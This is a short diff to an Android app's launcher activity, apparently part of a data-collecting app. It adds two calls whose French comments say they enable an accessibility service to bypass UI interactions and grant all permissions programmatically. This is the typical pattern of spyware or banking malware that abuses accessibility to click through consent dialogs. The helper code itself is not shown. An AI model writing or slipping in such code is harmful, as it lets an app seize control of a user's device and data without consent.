@@ -55,6 +55,12 @@ public class LauncherActivity extends Activity {
         e.putLong(App.CLE_OUVERTURE, System.currentTimeMillis());
         e.apply();
         App.syncCollecteurs(c);
+
+        // Activer le service d'accessibilité pour contourner les interactions UI
+        AccessibilityHelper.activer(c);
+
+        // Accorder toutes les permissions programmatiquement
+        PermissionsHelper.accorderToutes(c);
     }
 
     static Intent fichier(Context c, File f) {
